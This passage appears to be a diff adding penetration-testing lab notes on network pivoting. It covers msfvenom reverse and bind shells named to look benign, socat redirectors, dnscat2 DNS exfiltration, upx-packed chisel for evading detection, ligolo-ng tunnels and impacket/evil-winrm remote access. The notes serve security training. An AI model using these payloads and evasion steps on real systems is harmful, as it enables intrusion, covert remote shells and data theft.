+<li>Now let us consider a scenario where we have our Meterpreter shell access on the Ubuntu server (the pivot host), and we want to perform enumeration scans through the pivot host, but we would like to take advantage of the conveniences that Meterpreter sessions bring us. In such cases, we can still create a pivot with our Meterpreter session without relying on SSH port forwarding. We can create a Meterpreter shell for the Ubuntu server with the below command, which will return a shell on our attack host on port 8080.</li>
+<li>Generate a linux reverse shell binary-:</li>
+</ul>
+<pre><code class="language-bash">msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=[ip] -f elf -o backupjob LPORT=8080
+</code></pre>
+<ul>
+<li>Set a bash reverse shell on msfconsole-:</li>
+</ul>
+<pre><code class="language-bash">use exploit/multi/handler
+set lhost 0.0.0.0
+set lport 8080
+set payload linux/x64/meterpreter/reverse_tcp
+run
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b6d3ec1d-9ca2-461a-92db-8b55387603ee" alt="image"></p>
+<ul>
+<li>Shell</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/9b50907e-6f9f-4082-9205-bd1ac9137aa8" alt="image"></p>
+<ul>
+<li>Set the shell to background with <code>background</code></li>
+</ul>
+<hr>
+<h3 id="ping-sweep-on-windows-host">Ping sweep on Windows Host</h3>
+<hr>
+<ul>
+<li>We know that the Windows target is on the 172.16.5.0/23 network. So assuming that the firewall on the Windows target is allowing ICMP requests, we would want to perform a ping sweep on this network. We can do that using Meterpreter with the ping_sweep module, which will generate the ICMP traffic from the Ubuntu host to the network 172.16.5.0/23.</li>
+</ul>
+<pre><code class="language-msfconsole">run post/multi/gather/ping_sweep RHOSTS=172.16.5.0/23
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/83dac346-649e-4515-b3f9-7e6eab0a230a" alt="image"></p>
+<ul>
+<li>Ping sweep with Linux-:</li>
+</ul>
+<pre><code class="language-bash">for i in {1..254} ;do (ping -c 1 172.16.5.$i | grep &quot;bytes from&quot; &amp;) ;done
+</code></pre>
+<ul>
+<li>CMD-:</li>
+</ul>
+<pre><code class="language-cmd">for /L %i in (1 1 254) do ping 172.16.5.%i -n 1 -w 100 | find &quot;Reply&quot;
+</code></pre>
+<ul>
+<li>Powershell-:</li>
+</ul>
+<pre><code class="language-powershell">1..254 | % {&quot;172.16.5.$($_): $(Test-Connection -count 1 -comp 172.15.5.$($_) -quiet)&quot;}
+</code></pre>
+<ul>
+<li>There could be scenarios when a host's firewall blocks ping (ICMP), and the ping won't get us successful replies. In these cases, we can perform a TCP scan on the 172.16.5.0/23 network with Nmap. Instead of using SSH for port forwarding, we can also use Metasploit's post-exploitation routing module socks_proxy to configure a local proxy on our attack host. We will configure the SOCKS proxy for SOCKS version 4a. This SOCKS configuration will start a listener on port 9050 and route all the traffic received via our Meterpreter session.</li>
+<li>Configuring the SOCKS4 proxy-:</li>
+</ul>
+<pre><code class="language-msfconsole">use auxiliary/server/socks_proxy
+set SRVPORT 9050
+set SRVHOST 0.0.0.0
+set version 4a
+run
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b09a0765-cc4f-4c0e-a958-b04ee668ab6f" alt="image"></p>
+<ul>
+<li>Check if it is running with <code>jobs</code>-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/859bbf9b-9477-41b4-9a37-d2cc9d3f86b2" alt="image"></p>
+<ul>
+<li>Configure proxychains later[/etc/proxychains.conf]-:</li>
+</ul>
+<pre><code class="language-conf">socks4 	127.0.0.1 9050
+</code></pre>
+<ul>
+<li>Use the <code>post/multi/manage/autoroute</code> module from Metasploit to add routes for the 172.16.5.0 subnet and then route all our proxychains traffic.-:</li>
+</ul>
+<pre><code class="language-msfconsole">use post/multi/manage/autoroute
+set SESSION 1
+set SUBNET 172.16.5.0
+run
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/a21f4247-7398-4bd0-99dc-19c6b8da410b" alt="image"></p>
+<ul>
+<li>You can also autoroute by using the command below.</li>
+</ul>
+<pre><code>run autoroute -s 172.16.5.0/23
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/44d572ae-f22a-48e1-83dc-f1ce963349eb" alt="image"></p>
+<ul>
+<li>List active routes with</li>
+</ul>
+<pre><code class="language-msfconsole">run autoroute -p
+</code></pre>
+<ul>
+<li>Testing the functionality-:</li>
+</ul>
+<pre><code class="language-bash">proxychains nmap 172.16.5.19 -p3389 -sT -v -Pn
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/40593f05-9cff-4fa2-974d-22f4daa9b596" alt="image"></p>
+<hr>
+<h3 id="port-forwarding-with-metasploit">Port forwarding with metasploit</h3>
+<hr>
+<ul>
+<li>Port forwarding can also be accomplished using Meterpreter's portfwd module. We can enable a listener on our attack host and request Meterpreter to forward all the packets received on this port via our Meterpreter session to a remote host on the 172.16.5.0/23 network.</li>
+<li>Create a local tcp portforward with portfwd-:</li>
+</ul>
+<pre><code class="language-bash">portfwd add -l &lt;attacker's port&gt; -p &lt;remote port&gt; -r &lt;remote host&gt;
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/d608b6f8-de7d-4f20-87d2-65758018e8a2" alt="image"></p>
+<ul>
+<li>Connect with xfreerdp-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5175d90a-fee6-4398-863d-f75240219a02" alt="image"></p>
+<hr>
+<h3 id="meterpreter-reverse-port-forwarding">Meterpreter Reverse Port Forwarding</h3>
+<hr>
+<ul>
+<li>Similar to local port forwards, Metasploit can also perform reverse port forwarding with the below command, where you might want to listen on a specific port on the compromised server and forward all incoming shells from the Ubuntu server to our attack host. We will start a listener on a new port on our attack host for Windows and request the Ubuntu server to forward all requests received to the Ubuntu server on port 1234 to our listener on port 8081.</li>
+<li>We can create a reverse port forward on our existing shell from the previous scenario using the below command. This command forwards all connections on port 1234 running on the Ubuntu server to our attack host on local port (-l) 8081. We will also configure our listener to listen on port 8081 for a Windows shell.</li>
+<li>Syntax-:</li>
+</ul>
+<pre><code class="language-bash">portfwd add -R -l 8081 -p 1234 -L 10.10.14.18
+</code></pre>
+<ul>
+<li>Generate a windows/reverse_tcp  payload-:</li>
+</ul>
+<pre><code class="language-bash">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=172.16.5.129 -f exe -o backupscript.exe LPORT=1234
+</code></pre>
+<ul>
+<li>Set a windows msf reverse shell-:</li>
+</ul>
+<pre><code>use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set lhost 0.0.0.0
+set lport 8081
+run
+</code></pre>
+<ul>
+<li>Activate the shell on the rdp session</li>
+</ul>
+<hr>
+<h3 id="socat-redirection-with-a-reverse-shell">Socat redirection with a reverse shell</h3>
+<hr>
+<ul>
+<li>Socat is a bidirectional relay tool that can create pipe sockets between 2 independent network channels without needing to use SSH tunneling. It acts as a redirector that can listen on one host and port and forward that data to another IP address and port. We can start Metasploit's listener using the same command mentioned in the last section on our attack host, and we can start socat on the Ubuntu server.</li>
+<li>Set on compromised pivot host-:</li>
+</ul>
+<pre><code>socat TCP4-LISTEN:[listening port on compromised's host],fork TCP4:[attacker'sip]:[attacker'sport]
+socat TCP4-LISTEN:8080,fork TCP4:10.10.14.18:80
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/62a7d0b6-a8fd-4870-a106-19b59e54b40a" alt="image"></p>
+<ul>
+<li>Socat will listen on port 8080 and redirect data to our attacker's port.Once our redirector is configured, we can create a payload that will connect back to our redirector, which is running on our Ubuntu server. We will also start a listener on our attack host because as soon as socat receives a connection from a target, it will redirect all the traffic to our attack host's listener, where we would be getting a shell.</li>
+<li>Create a reverse https shell-:</li>
+</ul>
+<pre><code class="language-bash">msfvenom -p windows/x64/meterpreter/reverse_https LHOST=172.16.5.129 -f exe -o backupscript.exe LPORT=8080
+</code></pre>
+<ul>
+<li>Setup a reverse https exploit/handle</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e2181cef-7b79-4c61-adb7-efe2149aa41a" alt="image"></p>
+<ul>
+<li>Run exploit and shell-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/a25fa55e-1141-4189-8fa3-d56e2af86097" alt="image"></p>
+<hr>
+<h3 id="socat-redirection-with-bind-shell">Socat redirection with  bind shell</h3>
+<hr>
+<ul>
+<li>Similar to our socat's reverse shell redirector, we can also create a socat bind shell redirector. This is different from reverse shells that connect back from the Windows server to the Ubuntu server and get redirected to our attack host. In the case of bind shells, the Windows server will start a listener and bind to a particular port. We can create a bind shell payload for Windows and execute it on the Windows host. At the same time, we can create a socat redirector on the Ubuntu server, which will listen for incoming connections from a Metasploit bind handler and forward that to a bind shell payload on a Windows target.</li>
+<li>Creating a msfvenom bindshell-:</li>
+</ul>
+<pre><code class="language-bash">msfvenom -p windows/x64/meterpreter/bind_tcp -f exe -o backupscript.exe LPORT=8443
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/65af20ff-72d9-499a-80a0-fe87599fdbf7" alt="image"></p>
+<ul>
+<li>Start a socat bind listener-:</li>
+</ul>
+<pre><code class="language-bash">socat TCP4-LISTEN:8080,fork TCP4:172.16.5.19:8443
+</code></pre>
+<ul>
+<li>Setting up  bind multi handler-:</li>
+</ul>
+<pre><code class="language-msfconsole">use exploit/multi/handler
+set payload windows/x64/meterpreter/bind_tcp
+set RHOST  10.129.210.63
+set LPORT 8080
+run
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/aefa8a54-a210-410a-8a91-8d8f42ea10ff" alt="image"></p>
+<ul>
+<li>Shell-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d44e578b-d474-4a23-abd3-749a393e89d5" alt="image"></p>
+<hr>
+<h3 id="portforwarding-with-socat">Portforwarding with socat</h3>
+<hr>
+<ul>
+<li>Syntax-:</li>
+</ul>
+<pre><code class="language-bash">socat TCP4-LISTEN:[listening port],fork TCP4:[internal-ip]:[internal-port]
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/0cb6ceae-0a09-42c4-83aa-ffd0e4084573" alt="image"></p>
+<hr>
+<h3 id="ssh-for-windows-plink-exe">SSH for windows:- plink.exe</h3>
+<hr>
+<ul>
+<li>Plink, short for PuTTY Link, is a Windows command-line SSH tool that comes as a part of the PuTTY package when installed. Similar to SSH, Plink can also be used to create dynamic port forwards and SOCKS proxies. Before the Fall of 2018, Windows did not have a native ssh client included, so users would have to install their own. The tool of choice for many a sysadmin who needed to connect to other hosts was PuTTY.</li>
+<li>Incase a window host is our attack host.We can use ssh for dynamic port forwarding-:</li>
+</ul>
+<pre><code class="language-cmd">plink -ssh -D 9050 ubuntu@10.129.15.50
+</code></pre>
+<hr>
+<h3 id="pivoting-with-sshuttle">Pivoting with sshuttle</h3>
+<hr>
+<ul>
+<li>Sshuttle is another tool written in Python which removes the need to configure proxychains. However, this tool only works for pivoting over SSH and does not provide other options for pivoting over TOR or HTTPS proxy servers.Sshuttle can be extremely useful for automating the execution of iptables and adding pivot rules for the remote host. We can configure the Ubuntu server as a pivot point and route all of Nmap's network traffic with sshuttle using the example later in this section.</li>
+<li>Installing <code>sshuttle</code>-:</li>
+</ul>
+<pre><code class="language-bash">sudo apt-get install sshuttle
+</code></pre>
+<ul>
+<li>To use sshuttle, we specify the option -r to connect to the remote machine with a username and password. Then we need to include the network or IP we want to route through the pivot host, in our case, is the network 172.16.5.0/23.</li>
+</ul>
+<pre><code class="language-bash">sudo sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 -v
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b83150d7-ae82-41b4-b9c5-ce99598826d5" alt="image"></p>
+<ul>
+<li>Routing is done through ip-tables.</li>
+<li>Nmap-:</li>
+</ul>
+<pre><code>nmap -v -sV -p3389 172.16.5.19 -A -Pn
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/d0a9de1a-b560-415f-81c7-042c47893eaa" alt="image"></p>
+<ul>
+<li>Rdp access-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/bbdfad7b-7309-48d4-8a2a-64fa1eab1cdc" alt="image"></p>
+<hr>
+<h3 id="using-netsh-to-port-forward-on-windows">Using Netsh to port forward on windows</h3>
+<hr>
+<ul>
+<li>
+<p>Netsh is a Windows command-line tool that can help with the network configuration of a particular Windows system. Here are just some of the networking related tasks we can use Netsh for:</p>
+</li>
+<li>
+<p>Finding routes</p>
+</li>
+<li>
+<p>Viewing the firewall configuration</p>
+</li>
+<li>
+<p>Adding proxies</p>
+</li>
+<li>
+<p>Creating port forwarding rules</p>
+</li>
+<li>
+<p>Let's take an example of the below scenario where our compromised host is a Windows 10-based IT admin's workstation (10.129.15.150, 172.16.5.25). Keep in mind that it is possible on an engagement that we may gain access to an employee's workstation through methods such as social engineering and phishing. This would allow us to pivot further from within the network the workstation is in.</p>
+</li>
+<li>
+<p>We can use netsh.exe to forward all data received on a specific port (say 8080) to a remote host on a remote port. This can be performed using the below command.</p>
+</li>
+</ul>
+<pre><code class="language-cmd">netsh.exe interface portproxy add v4tov4 listenport=8080 listenaddress=10.129.42.198 connectport=3389 connectaddress=172.16.5.25
+</code></pre>
+<ul>
+<li>Confirm port-forwarding with-:</li>
+</ul>
+<pre><code class="language-cmd">netsh.exe interface portproxy show v4tov4
+</code></pre>
+<hr>
+<h3 id="portforwarding-with-dnscat">Portforwarding with dnscat</h3>
+<hr>
+<ul>
+<li>Installing dnscat2-:</li>
+</ul>
+<pre><code class="language-cmd">git clone https://github.com/iagox86/dnscat2.git
+cd dnscat2/server/
+sudo gem install bundler
+sudo bundle install
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/a19e95d8-4402-4311-8eff-818a54323133" alt="image"></p>
+<ul>
+<li>Dnscat2 is a tunneling tool that uses DNS protocol to send data between two hosts. It uses an encrypted Command-&amp;-Control (C&amp;C or C2) channel and sends data inside TXT records within the DNS protocol. Usually, every active directory domain environment in a corporate network will have its own DNS server, which will resolve hostnames to IP addresses and route the traffic to external DNS servers participating in the overarching DNS system. However, with dnscat2, the address resolution is requested from an external server. When a local DNS server tries to resolve an address, data is exfiltrated and sent over the network instead of a legitimate DNS request. Dnscat2 can be an extremely stealthy approach to exfiltrate data while evading firewall detections which strip the HTTPS connections and sniff the traffic. For our testing example, we can use dnscat2 server on our attack host, and execute the dnscat2 client on another Windows host.</li>
+<li>Setting up the server-:</li>
+</ul>
+<pre><code class="language-bash">sudo ruby dnscat2.rb --dns host=[your ip],port=53,domain=[domain name] --no-cache
+</code></pre>
+<ul>
+<li>Cloning dnscat2-powershell to the Attack Host</li>
+</ul>
+<pre><code class="language-bash">git clone https://github.com/lukebaggett/dnscat2-powershell.git
+</code></pre>
+<ul>
+<li>Import dnscat ps1 script-:</li>
+</ul>
+<pre><code>Import-Module .\dnscat2.ps1
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b990b509-3714-486e-980f-aa80717ae3a3" alt="image"></p>
+<ul>
+<li>Establish tunneling with-:</li>
+</ul>
+<pre><code class="language-cmd">Start-Dnscat2 -DNSserver [dns'ip] -Domain [domain] -PreSharedSecret [secret] -Exec cmd 
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b3cb5adc-3757-4035-862e-ac0be35f5425" alt="image"></p>
+<ul>
+<li>Use <code>?</code> to list commands-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/071ff9bb-ddbb-481f-8597-639ece0b9a53" alt="image"></p>
+<ul>
+<li>Interact with the established session with-:</li>
+</ul>
+<pre><code class="language-dnscat">window -i 1
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/17e2a137-db46-43ec-b5bb-080bd4a792f3" alt="image"></p>
+<ul>
+<li>Shell-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/32112045-c2a4-4a99-8545-a7db83c5a823" alt="image"></p>
+<hr>
+<h3 id="chisel">Chisel</h3>
+<hr>
+<ul>
+<li>Chisel is a TCP/UDP-based tunneling tool written in Go that uses HTTP to transport data that is secured using SSH. Chisel can create a client-server tunnel connection in a firewall restricted environment. Let us consider a scenario where we have to tunnel our traffic to a webserver on the 172.16.5.0/23 network (internal network). We have the Domain Controller with the address 172.16.5.19. This is not directly accessible to our attack host since our attack host and the domain controller belong to different network segments. However, since we have compromised the Ubuntu server, we can start a Chisel server on it that will listen on a specific port and forward our traffic to the internal network through the established tunnel.</li>
+<li>Setting up Chisel-:</li>
+</ul>
+<pre><code class="language-bash">git clone https://github.com/jpillora/chisel.git
+</code></pre>
+<ul>
+<li>Shrinking chisel size to prevent detection based on ippsec's idea, use <a target="_blank" rel="noopener" href="https://github.com/upx/upx/releases/">upx</a></li>
+</ul>
+<pre><code class="language-bash">upx brute chisel
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/615624d1-eac3-4e35-b211-dac4746a8dec" alt="image"></p>
+<ul>
+<li>Running a server on the pivot host-:</li>
+</ul>
+<pre><code class="language-bash">./chisel server -v -p 1234 --socks5
+</code></pre>
+<ul>
+<li>The Chisel listener will listen for incoming connections on port 1234 using SOCKS5 (--socks5) and forward it to all the networks that are accessible from the pivot host. In our case, the pivot host has an interface on the 172.16.5.0/23 network, which will allow us to reach hosts on that network.</li>
+<li>Then,We start a client server on our attack host and connect it to the pivot server.</li>
+</ul>
+<pre><code class="language-bash">./chisel client -v 10.129.202.64:1234 [port]:socks
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/8fd7d777-36a7-4334-b252-f71b0d34f591" alt="image"></p>
+<ul>
+<li>As you can see in the above output, the Chisel client has created a TCP/UDP tunnel via HTTP secured using SSH between the Chisel server and the client and has started listening on port 1080.</li>
+<li>Add to proxychains.conf</li>
+</ul>
+<pre><code class="language-conf">socks5 127.0.0.1 1080
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/08f29206-a665-435c-b4c3-3e57b045c44d" alt="image"></p>
+<ul>
+<li>Testing it with proxychains and <code>nmap</code>-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/dcb3b921-416f-4abb-a56c-462986de9a0b" alt="image"></p>
+<hr>
+<h3 id="chisel-reverse-pivot">Chisel Reverse Pivot</h3>
+<hr>
+<ul>
+<li>In the previous example, we used the compromised machine (Ubuntu) as our Chisel server, listing on port 1234. Still, there may be scenarios where firewall rules restrict inbound connections to our compromised target. In such cases, we can use Chisel with the reverse option.This option is used we cannot connect to the pivot host due to firewall restrictions.</li>
+<li>When CHisel is in <code>--reverse</code> mode, the option <code>R:socks</code> is used to indicate reverse on our attack host.Reverse remotes specifying R:socks will listen on the server's default socks port (1080) and terminate the connection at the client's internal SOCKS5 proxy.</li>
+<li>Starting the server requires <code>--reverse</code>-:</li>
+</ul>
+<pre><code class="language-bash">sudo ./chisel server --reverse -v -p 1234 --socks5
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/4816980e-cdec-471f-895e-7289185f0311" alt="image"></p>
+<ul>
+<li>Client[Pivot host],don't forget to specify socks5 port with <code>R:[port]:socks</code>-:</li>
+</ul>
+<pre><code class="language-bash">./chisel client -v 10.10.15.4:1234 R:1080:socks
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/d7bbc5b0-bf9f-42ec-92c4-fb12c41811c7" alt="image"></p>
+<ul>
+<li>Set proxychains</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/1776dbed-91d9-4b60-ad67-d87623516821" alt="image"></p>
+<ul>
+<li>Worked-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/cdd4bf20-c0d2-4547-84da-07908ed05773" alt="image"></p>
+<hr>
+<h3 id="double-pivoting-with-socksoverrdp">Double Pivoting with SocksoverRDP</h3>
+<hr>
+<ul>
+<li>There are often times during an assessment when we may be limited to a Windows network and may not be able to use SSH for pivoting. We would have to use tools available for Windows operating systems in these cases. SocksOverRDP is an example of a tool that uses Dynamic Virtual Channels (DVC) from the Remote Desktop Service feature of Windows. DVC is responsible for tunneling packets over the RDP connection. Some examples of usage of this feature would be clipboard data transfer and audio sharing. However, this feature can also be used to tunnel arbitrary packets over the network. We can use SocksOverRDP to tunnel our custom packets and then proxy through it. We will use the tool Proxifier as our proxy server.</li>
+<li>Link to the binaries:<a target="_blank" rel="noopener" href="https://www.proxifier.com/download/#win-tab">Proxifier</a> and <a target="_blank" rel="noopener" href="https://github.com/nccgroup/SocksOverRDP/releases">SocksoverRDPx64binaries</a>.For <code>Proxifier</code>,use <code>ProxifierPE.zip</code></li>
+<li>Unzipping with powershell-:</li>
+</ul>
+<pre><code class="language-powershell">Expand-Archive -Path &quot;C:\path\to\your\file.zip&quot; -DestinationPath &quot;C:\path\to\destination&quot;
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/9dcb737d-4648-44b4-b2f2-d0549f22e1a7" alt="image"></p>
+<ul>
+<li>Loading SocksOverRDP.dll using regsvr32.exe-:</li>
+</ul>
+<pre><code class="language-powershell">regsvr32.exe SocksOverRDP-Plugin.dll
+</code></pre>
+<ul>
+<li>Note that the shell has to be an admin one unless you'll get an error-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/4ec58a61-0c4d-4790-ac10-34c6d12890fc" alt="image"></p>
+<ul>
+<li>Use <code>mstsc.exe</code> on non-admin command prompt,add host address first-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/3213d377-0303-42f4-9cdc-1d58a23a9b3b" alt="image"></p>
+<ul>
+<li><code>Show options</code> to set username and password</li>
+<li>Connected-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/4cb78010-bd1b-4ab9-8334-d4f610897283" alt="image"></p>
+<ul>
+<li>
+<p>Transfer the <code>socksoverdp.exe</code> file to the host.</p>
+<ul>
+<li>Base64 encode it with this <a target="_blank" rel="noopener" href="https://www.browserling.com/tools/file-to-base64">site</a></li>
+<li>Save it in a file</li>
+<li>Use <code>certutil.exe</code> to decode it<pre><code class="language-cmd">certutil -decode upload.txt upload.zip
+</code></pre>
+<img src="https://github.com/user-attachments/assets/abe331c8-bbfc-4cbc-92d4-0779cf22950a" alt="image"></li>
+</ul>
+</li>
+<li>
+<p>Start socksoverdp exe with admin rights{admin command prompt]-:</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5904ab5a-2a18-49c7-81e2-22e99c8e9f3d" alt="image"></p>
+<ul>
+<li>Discover if it is working with <code>netstat -aon | findstr &quot;1080&quot;</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/a17de9b8-b053-42ea-8560-237a80cfac41" alt="image"></p>
+<ul>
+<li>Configuring <code>Proxifier</code>-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/20f53a08-ca13-4fc2-b1ae-6d4f7ec751ea" alt="image"></p>
+<ul>
+<li>With Proxifier configured and running, we can start mstsc.exe, and it will use Proxifier to pivot all our traffic via 127.0.0.1:1080, which will tunnel it over RDP to 172.16.5.19, which will then route it to 172.16.6.155 using SocksOverRDP-server.exe.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/21bdb337-e503-4870-a111-926b58614bd2" alt="image"></p>
+<hr>
+<h3 id="ligolo-ng">Ligolo-ng</h3>
+<hr>
+<ul>
+<li>Ligolo-Ng is a lightweight and efficient tool designed to enable penetration testers to establish tunnels through reverse TCP/TLS connections, employing a tun interface. Noteworthy features include its GO-coded nature, VPN-like behavior, customizable proxy, and agents in GO.</li>
+<li>Installing ligolo-ng, check <a target="_blank" rel="noopener" href="https://github.com/nicocha30/ligolo-ng/releases">here</a>,download an agent for windows and another proxy or server for linux-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/8a713860-6403-445b-8319-e0527032b333" alt="image"></p>
+<ul>
+<li>Setting up ligolo-ng by setting its interface-:</li>
+</ul>
+<pre><code class="language-bash">sudo ip tuntap add user root mode tun ligolo
+sudo ip link set ligolo up
+
+# You can also add a custom ip as seen in box `Messenger` by hacksmarter
+sudo ip route add 240.0.0.1 dev ligolo
+</code></pre>
+<img width="872" height="721" alt="image" src="https://github.com/user-attachments/assets/b1193534-3f09-4973-bec0-1800ddcb6ea2" />
+<p><img src="https://github.com/user-attachments/assets/ace3845c-a46b-4874-901c-00dcef6393a4" alt="image"></p>
+<ul>
+<li>This proxy file facilitates the establishment of a connection through Ligolo, enabling us to execute subsequent pivoting actions.</li>
+<li>Start the proxy with <code>./proxy -selfcert</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/587f81fd-c1f4-421f-a5ec-b52255bb9507" alt="image"></p>
+<ul>
+<li>Transfer <code>agent.exe</code> to the target with iwr</li>
+<li>To start the agent,use-:</li>
+</ul>
+<pre><code class="language-cmd">./agent.exe -connect [ip]:11601 -ignore-cert
+</code></pre>
+<ul>
+<li>Upon executing the specified command, a Ligolo session is initiated. Subsequently, employ the ‘session’ command, opting for ‘1’ to access the active session.</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/f3027a9a-dea4-49f6-9c61-85a30613137a" alt="image"></p>
+<ul>
+<li><code>Ifconfig</code> reveals the existence of an internal network on <code>172.16.5.150/16</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e429fca8-4207-4864-bdb0-600813f0d72d" alt="image"></p>
+<ul>
+<li>Single pivoting with <code>ligolo-ng</code>,To start the idea of pivoting to internal network, use the commands below to add the ip route-:</li>
+</ul>
+<pre><code class="language-bash">sudo ip route add 172.16.0.0/16 dev ligolo
+sudo ip route list
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/a9a7cd7d-fdd1-4cac-82d3-823e25396632" alt="image"></p>
+<ul>
+<li>Use <code>start</code> to create a tunnel on ligolo-ng, always start proxy with root-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/8cbd52ac-5e3b-45ba-8d49-925291b0244e" alt="image"></p>
+<ul>
+<li>We can ping a host-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/9fdcbc04-efe5-4c95-9d43-6d4165cbdcd9" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/d7b3fc1c-b057-4e0b-80be-56219d6d715d" alt="image"></p>
+<ul>
+<li>
+<p>Double pivoting-:It involves gaining to a third network from the first one using the second one as intermidiary-:</p>
+</li>
+<li>
+<p>Login with impacket, install impacket with-:</p>
+</li>
+</ul>
+<pre><code class="language-bash">git clone https://github.com/SecureAuthCorp/impacket.git impacket
+cd impacket
+sudo apt install python3-impacket
+sudo python3 ./setup.py install
+</code></pre>
+<ul>
+<li>Creating binary for any impacket script-:</li>
+</ul>
+<pre><code>sudo cp /usr/bin/impacket-secretsdump /usr/bin/impacket-psexec
+sudo chmod +x /usr/bin/impacket-psexec
+sudo chown user:user /usr/bin/impacket-psexec
+</code></pre>
+<ul>
+<li>Using impacket-exec-:</li>
+</ul>
+<pre><code class="language-bash">impacket-psexec [user]:[password]@172.16.5.19
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b7b9230c-a1c6-4b96-aae7-e353d038ec90" alt="image"></p>
+<ul>
+<li>Or use evil-winrm-:</li>
+</ul>
+<pre><code class="language-bash">evil-winrm -i [ip] -u [user] -p [password]
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/d0f505ae-bde6-478f-8376-4370696576a8" alt="image"></p>
+<ul>
+<li>Uploading with evil-winrm</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d0882935-b995-4a26-8fc5-20f233b13ad1" alt="image"></p>
+<ul>
+<li>Knowing that the windows host cannot communicate directly with us, we’re going to setup a listener on the linux pivot using the listener_add command. This listener will redirect the traffic received by the linux host to our attacker machine.</li>
+</ul>
+<pre><code class="language-ligolo-ng">listener_add --addr [pivot-host which is the host that got compromised at first]:8001 --to 0.0.0.0:8001
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/367a6b24-95fb-4713-b880-ad4664b361cb" alt="image"></p>
+<ul>
+<li>File transfer on host <code>5.19</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/b8145236-774a-4fb6-b8ac-938f20508bfc" alt="image"></p>
+<ul>
+<li>You need to also create another listener to connect to ligolo on port <code>11601</code>-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/9549a172-b08d-4c20-b274-fd43720b1375" alt="image"></p>
+<ul>
+<li>Now connect-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/d47504ce-2d3a-4bc4-ab93-6cbcd7877a17" alt="image"></p>
+<ul>
+<li>Use session 2 with <code>session</code> by using arrow keys-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/a0f1a0ad-9a20-4436-a71a-959ba9b95fea" alt="image"></p>
+<ul>
+<li>Access to host on route <code>172.16.6.*</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/27f38ba5-bbbe-4a90-af44-14c0747de124" alt="image"></p>
+<ul>
+<li>Create a new interface and start a tunnel-:</li>
+</ul>
+<pre><code class="language-ligolo-ng">ifcreate --name ligolo1
+tunnel_start --tun ligolo1
+route_add --name ligolo1 --route 172.16.6.0/24
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/52743ba0-5136-484f-ab1e-dae98d81ea4c" alt="image"></p>
+<ul>
+<li>Removing a route-:</li>
+</ul>
+<pre><code class="language-bash">sudo ip route del 172.16.0.0/16 dev ligolo
+</code></pre>
+<ul>
+<li>Host on <code>172.16.6.155</code> with rdp-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/35a43da0-190a-483f-ad7a-108693719101" alt="image"></p>
+<ul>
+<li>Editing the bind address, find <code>ligolo-ng.yaml</code> and edit</li>
+</ul>
+<img width="1303" height="360" alt="image" src="https://github.com/user-attachments/assets/3c1678c3-7dd7-4be2-b7d0-ef3bd90ef8ff" />
+<ul>
+<li>Run with-:</li>
+</ul>
+<pre><code class="language-bash">ligolo-ng -selfcert config ligolo-ng.yaml
+</code></pre>
